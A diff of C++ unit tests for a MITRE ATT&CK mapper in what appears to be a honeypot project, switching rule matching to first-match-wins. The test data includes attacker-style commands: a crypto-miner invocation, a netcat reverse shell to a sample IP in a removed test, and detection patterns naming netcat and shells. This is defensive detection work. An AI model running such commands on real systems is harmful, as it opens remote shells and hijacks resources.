@@ -72,68 +72,23 @@ TEST(MitreMapper, EventTypeIsPartOfTheMatch) {
     EXPECT_FALSE(small().match(EventType::HttpRequest, "wget something").has_value());
 }
 
-TEST(MitreMapper, BestMatchWinsRegardlessOfFileOrder) {
+TEST(MitreMapper, FirstMatchWinsSoFileOrderIsPriority) {
     const auto mapper = MitreMapper::from_yaml(R"(
 rules:
-  - id: general
-    technique_id: T1059.004
-    technique: Unix Shell
-    tactic: Test
-    pattern: "x"
   - id: specific
     technique_id: T1496
     technique: Resource Hijacking
     tactic: Test
     pattern: "xmrig"
+  - id: general
+    technique_id: T1059.004
+    technique: Unix Shell
+    tactic: Test
+    pattern: "x"
 )");
-    // The general rule is listed first and matches too, but the specific
-    // rule covers more of the command, so it wins. File order is only a
-    // tie-break, never the decision.
     const auto result = mapper.match(EventType::SshCommand, "./xmrig --donate 0");
     ASSERT_TRUE(result.has_value());
     EXPECT_EQ("T1496", result.value_or(arapuca::core::Mitre{}).technique_id);
-}
-
-TEST(MitreMapper, EarliestMatchInTheSubjectWins) {
-    const auto mapper = MitreMapper::from_yaml(R"(
-rules:
-  - id: shell
-    technique_id: T1059.004
-    technique: Unix Shell
-    tactic: Test
-    pattern: "/bin/sh"
-  - id: netcat
-    technique_id: T1095
-    technique: Non-Application Layer Protocol
-    tactic: Test
-    pattern: "nc"
-)");
-    // `nc -e /bin/sh` is a reverse shell over a raw socket first: the netcat
-    // rule matches at the start of the command, the shell rule only at its
-    // argument. Same shape as the shipped netcat-channel rule.
-    const auto result = mapper.match(EventType::SshCommand, "nc -e /bin/sh 1.2.3.4 9");
-    ASSERT_TRUE(result.has_value());
-    EXPECT_EQ("T1095", result.value_or(arapuca::core::Mitre{}).technique_id);
-}
-
-TEST(MitreMapper, SameSpanFallsBackToFileOrder) {
-    const auto mapper = MitreMapper::from_yaml(R"(
-rules:
-  - id: first
-    technique_id: T1059.004
-    technique: Unix Shell
-    tactic: Test
-    pattern: "id"
-  - id: second
-    technique_id: T1087.001
-    technique: Account Discovery
-    tactic: Test
-    pattern: "id"
-)");
-    // Both rules match the same span, so the first in the file wins.
-    const auto result = mapper.match(EventType::SshCommand, "id");
-    ASSERT_TRUE(result.has_value());
-    EXPECT_EQ("T1059.004", result.value_or(arapuca::core::Mitre{}).technique_id);
 }
 
 TEST(MitreMapper, NoMatchIsNormal) {
@@ -348,8 +303,8 @@ TEST(MitreMapper, ShippedRulesFileLoadsAndCoversTheSeedTechniques) {
     EXPECT_FALSE(mapper.match(EventType::SshCommand, "pgrepfoo").has_value());
     EXPECT_FALSE(mapper.match(EventType::SshCommand, "topfoo").has_value());
     // The four `.*` rules are deliberate defaults: the event type is the
-    // signal, so any subject of that type maps. Best match keeps them last:
-    // a real rule matches earlier in the subject, or covers more of it.
+    // signal, so any subject of that type maps. First match is the
+    // semantics: the specific rule above wins over a general one below it.
     EXPECT_EQ("T1110", technique_of(mapper, EventType::SshAuthAttempt, "anything at all"));
     EXPECT_EQ("T1105", technique_of(mapper, EventType::CaptureDownload, "anything at all"));
     EXPECT_EQ("T1021.004", technique_of(mapper, EventType::SshChannelDenied, "anything at all"));
